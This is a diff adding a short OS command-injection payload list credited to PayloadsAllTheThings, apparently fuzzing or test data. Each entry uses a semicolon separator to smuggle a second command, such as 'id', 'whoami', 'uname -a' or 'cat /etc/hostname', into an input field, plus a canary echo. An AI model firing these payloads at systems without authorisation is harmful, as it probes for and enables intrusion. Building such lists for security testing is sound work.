@@ -1,0 +1,10 @@
+# cmdi / semicolon — shell separator payloads. Provenance:
+# PayloadsAllTheThings OS-Command-Injection § unix-separators.
+; id
+; whoami
+; cat /etc/hostname
+; echo aranumcanary
+; uname -a
+test;id
+test;whoami
+;hostname
